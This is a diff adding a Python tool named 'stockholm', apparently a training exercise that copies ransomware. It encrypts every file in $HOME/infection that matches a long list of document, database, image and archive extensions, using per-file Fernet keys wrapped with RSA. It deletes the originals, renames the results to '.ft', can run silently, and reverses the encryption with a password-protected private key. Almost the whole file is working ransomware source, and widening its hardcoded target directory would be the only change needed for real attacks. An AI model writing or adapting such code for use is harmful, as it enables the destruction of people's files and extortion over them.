@@ -1,0 +1,356 @@
+#!/usr/bin/env python3
+
+import argparse
+import sys
+from pathlib import Path
+from cryptography.fernet import Fernet, InvalidToken
+from keygen import CryptoRSA
+
+VERSION = "1.1"
+MAGIC = "FORTY2!"
+FT_EXTENSION = ".ft"
+RSA_CIPHER_LEN = 256
+MAGIC_BYTES = MAGIC.encode("utf-8")
+HOME_DIR_PATH = Path.home()
+DIR = Path.home()/"infection"
+DIR_PATH = Path(DIR)
+EXTENSIONS = {
+  ".123",
+  ".jpeg",
+  ".rb",
+  ".602",
+  ".jpg",
+  ".rtf",
+  ".doc",
+  ".js",
+  ".sch",
+  ".3dm",
+  ".jsp",
+  ".sh",
+  ".3ds",
+  ".key",
+  ".sldm",
+  ".3g2",
+  ".lay",
+  ".sldm",
+  ".3gp",
+  ".lay6",
+  ".sldx",
+  ".7z",
+  ".ldf",
+  ".slk",
+  ".accdb",
+  ".m3u",
+  ".sln",
+  ".aes",
+  ".m4u",
+  ".snt",
+  ".ai",
+  ".max",
+  ".sql",
+  ".ARC",
+  ".mdb",
+  ".sqlite3",
+  ".asc",
+  ".mdf",
+  ".sqlitedb",
+  ".asf",
+  ".mid",
+  ".stc",
+  ".asm",
+  ".mkv",
+  ".std",
+  ".asp",
+  ".mml",
+  ".sti",
+  ".avi",
+  ".mov",
+  ".stw",
+  ".backup",
+  ".mp3",
+  ".suo",
+  ".bak",
+  ".mp4",
+  ".svg",
+  ".bat",
+  ".mpeg",
+  ".swf",
+  ".bmp",
+  ".mpg",
+  ".sxc",
+  ".brd",
+  ".msg",
+  ".sxd",
+  ".bz2",
+  ".myd",
+  ".sxi",
+  ".c",
+  ".myi",
+  ".sxm",
+  ".cgm",
+  ".nef",
+  ".sxw",
+  ".class",
+  ".odb",
+  ".tar",
+  ".cmd",
+  ".odg",
+  ".tbk",
+  ".cpp",
+  ".odp",
+  ".tgz",
+  ".crt",
+  ".ods",
+  ".tif",
+  ".cs",
+  ".odt",
+  ".tiff",
+  ".csr",
+  ".onetoc2",
+  ".txt",
+  ".csv",
+  ".ost",
+  ".uop",
+  ".db",
+  ".otg",
+  ".uot",
+  ".dbf",
+  ".otp",
+  ".vb",
+  ".dch",
+  ".ots",
+  ".vbs",
+  ".der",
+  ".ott",
+  ".vcd",
+  ".dif",
+  ".p12",
+  ".vdi",
+  ".dip",
+  ".PAQ",
+  ".vmdk",
+  ".djvu",
+  ".pas",
+  ".vmx",
+  ".docb",
+  ".pdf",
+  ".vob",
+  ".docm",
+  ".pem",
+  ".vsd",
+  ".docx",
+  ".pfx",
+  ".vsdx",
+  ".dot",
+  ".php",
+  ".wav",
+  ".dotm",
+  ".pl",
+  ".wb2",
+  ".dotx",
+  ".png",
+  ".wk1",
+  ".dwg",
+  ".pot",
+  ".wks",
+  ".edb",
+  ".potm",
+  ".wma",
+  ".eml",
+  ".potx",
+  ".wmv",
+  ".fla",
+  ".ppam",
+  ".xlc",
+  ".flv",
+  ".pps",
+  ".xlm",
+  ".frm",
+  ".ppsm",
+  ".xls",
+  ".gif",
+  ".ppsx",
+  ".xlsb",
+  ".gpg",
+  ".ppt",
+  ".xlsm",
+  ".gz",
+  ".pptm",
+  ".xlsx",
+  ".h",
+  ".pptx",
+  ".xlt",
+  ".hwp",
+  ".ps1",
+  ".xltm",
+  ".ibd",
+  ".psd",
+  ".xltx",
+  ".iso",
+  ".pst",
+  ".xlw",
+  ".jar",
+  ".rar",
+  ".zip",
+  ".java",
+  ".raw"}
+
+crypto_rsa = CryptoRSA()
+
+class StockholmError(Exception):
+    """Base class for all errors"""
+
+class Stockholm:
+
+    @staticmethod
+    def walk(path, errors):
+        try:
+            entries = list(path.iterdir()) # unreadable directory
+        except OSError as e:
+            errors.append(f"{path}: {e}")
+            return
+        for entry in entries:
+            try:
+                if entry.is_dir() and not entry.is_symlink():
+                    yield from Stockholm.walk(entry, errors)
+                elif entry.is_file() and not entry.is_symlink():
+                    yield entry
+            except OSError as e:
+                errors.append(f"{entry}: {e}")
+
+    @staticmethod
+    def get_files_to_encrypt():
+        errors = []
+        files = [f for f in Stockholm.walk(DIR_PATH, errors) if f.suffix in EXTENSIONS]
+        return files, errors
+
+
+    @staticmethod
+    def get_files_to_decrypt():
+        errors = []
+        files = []
+        for file in Stockholm.walk(DIR_PATH, errors):
+            if file.suffix != FT_EXTENSION:
+                continue
+            try:
+                with file.open("rb") as file_header:
+                    header = file_header.read(len(MAGIC))
+                if header == MAGIC_BYTES:
+                    files.append(file)
+            except OSError as e:
+                errors.append(f"{file}: {e}")
+        return files, errors
+
+    @staticmethod
+    def write_to_file(file, tmp, data, new_filename):
+        target = file.with_name(new_filename)
+        tmp.write_bytes(data)
+        tmp.replace(target) # write to target
+        file.unlink()
+        tmp.unlink(missing_ok=True)
+
+    @staticmethod
+    def encrypt(rsa_public_key) -> list:
+        """
+        Encrypt files in DIR with extension in EXTENSIONS with aes key.
+        Encrypt each aes key with RSA public key and add as header along with MAGIC_BYTES
+        to each encrypted file and add FT_EXTENSION to the files.
+        """
+        encrypted_files = []
+        files, errors = Stockholm.get_files_to_encrypt()
+        for file in files:
+            aes_key = Fernet.generate_key()
+            fernet = Fernet(aes_key) # object
+            tmp = file.with_name("." + file.name + FT_EXTENSION + "t") # construct path object
+            try:
+                encrypted_aes_key = crypto_rsa.encrypt(aes_key, rsa_public_key) # raises ValueError
+                encrypted_data = fernet.encrypt(file.read_bytes())
+                # encrypt and add FT_EXTENSION
+                data = MAGIC_BYTES + encrypted_aes_key + encrypted_data
+                Stockholm.write_to_file(file, tmp, data, file.name + FT_EXTENSION)
+                encrypted_files.append(file)
+            except (OSError, ValueError) as e:
+                tmp.unlink(missing_ok=True)
+                errors.append(f"{file}: {e}")
+        return encrypted_files, errors
+
+    @staticmethod
+    def extract_data(file):
+        """
+        strips MAGIC from header, extracts RSA ciphertext and encrypted data
+        """
+        # RSA-2048 ciphertext is 256 bytes
+        header_len = len(MAGIC) + RSA_CIPHER_LEN
+        return file[len(MAGIC):header_len], file[header_len:]
+
+    @staticmethod
+    def decrypt(rsa_private_key) -> list:
+        """
+        Decrypt files in DIR with FT_EXTENSION and MAGIC_BYTES.
+        Split the header (MAGIC_BYTES + encryted aes key), decrypt aes key with
+        RSA private key and decrypt the data with aes key
+        """
+        decrypted_files = []
+        files, errors = Stockholm.get_files_to_decrypt()
+        for file in files:
+            tmp = file.with_name("." + file.name + "t") # construct path object
+            try:
+                encrypted_key, encrypted_data = Stockholm.extract_data(file.read_bytes())
+                aes_key = crypto_rsa.decrypt(encrypted_key, rsa_private_key) # raises ValueError
+                fernet = Fernet(aes_key) # object
+                data = fernet.decrypt(encrypted_data)
+                # decrypt and remove FT_EXTENSION
+                Stockholm.write_to_file(file, tmp, data, file.name[:-len(FT_EXTENSION)])
+                decrypted_files.append(file)
+            except (OSError, ValueError, InvalidToken) as e:
+                tmp.unlink(missing_ok=True)
+                errors.append(f"{file}: {e}")
+        return decrypted_files, errors
+
+def parse_args(argv=None) -> argparse.Namespace:
+    parser = argparse.ArgumentParser(prog="stockholm")
+    group = parser.add_mutually_exclusive_group(required=True)
+    group.add_argument("-v", "--version", action="version", version=VERSION, help="version of the program")
+    group.add_argument("-e", "--encrypt", metavar="RSA_PUBLIC_KEY", help="encrypt files in $HOME/infection using the RSA public key generated by keygen.py")
+    group.add_argument("-r", "--reverse", metavar="RSA_PRIVATE_KEY", help="reverse the encryption using RSA private key and secret password")
+    parser.add_argument("-s", "--silent", action="store_true", help="suppress encrypted filename output")
+    return parser.parse_args(argv)    
+
+def main(argv=None) -> int:
+    args = parse_args(argv)
+    if not sys.platform.startswith("linux"):
+        if not args.silent:
+            print("This program only supports Linux.", file=sys.stderr)
+        return 1
+    stkm = Stockholm()
+    try:
+        if args.encrypt is not None:
+            # file -> encrypted with aes key -> aes key + file encrypted with public RSA key
+            files, errors = stkm.encrypt(crypto_rsa.load_public_key(args.encrypt))
+            if not args.silent:
+                if files:
+                    print(f"Files encrypted:\n{files}")
+                if errors:
+                    print(f"Encryption errors:\n{errors}", file=sys.stderr)
+        # encrypted data + aes key -> decrypt aes key with private RSA key -> decrypt data with aes key
+        elif args.reverse is not None:
+            # prompt the user for a password without displaying it on the screen with getpass
+            try:
+                password = crypto_rsa.get_password()
+            except EOFError:
+                return 0
+            files, errors = stkm.decrypt(crypto_rsa.load_private_key(args.reverse, password))
+            if not args.silent:
+                if files and not errors:
+                    print("Decrypted all files")
+                elif errors:
+                    print(f"Decryption errors:\n{errors}", file=sys.stderr)
+    except (OSError, ValueError, StockholmError) as exc:
+        if not args.silent:
+            print(f"error: {exc}", file=sys.stderr)
+        return 1
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
